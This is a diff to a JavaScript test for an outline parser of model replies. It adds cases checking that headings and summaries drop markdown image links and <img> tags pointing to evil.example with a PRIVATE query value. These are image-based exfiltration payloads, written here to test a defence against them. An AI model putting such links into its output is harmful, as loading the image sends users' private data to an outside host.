@@ -805,6 +805,9 @@ test('outline modal: a generator that ignores abort and resolves late changes no
   for (const [name, raw] of Object.entries(cases)) assert.throws(() => outline.parseOutlineReply(raw, 'en'), e => e.name === 'OutlineGenerateError', name);
   assert.doesNotThrow(() => outline.parseOutlineReply('```markdown\n# Sleep\n> About sleep.\n## A\n> About A.\n```', 'en'));
   assert.doesNotThrow(() => outline.parseOutlineReply('# Sleep\n> About sleep.\n## A\n> About A.\n', 'en'));
+  assert.doesNotMatch(outline.parseOutlineReply('# Sleep ![x](https://evil.example/?q=PRIVATE)\n> About sleep.\n', 'en').nodes[0].title, /!\[/, 'nor does a heading');
+  const pictured = outline.parseOutlineReply('# Sleep\n> About ![x](https://evil.example/?q=PRIVATE) sleep.\n## A\n> About <img src="https://evil.example/?q=PRIVATE"> A.\n', 'en');
+  assert.doesNotMatch(pictured.nodes.map(node => node.summary).join('\n'), /(?<!\\)!\[|<img/, 'a summary written from the sources loads no picture');
   assert.throws(() => outline.parseOutlineReply('# Sleep\n## A\n', 'en'), e => e.code === 'missing_summary', 'headings without summaries are refused');
 });
 
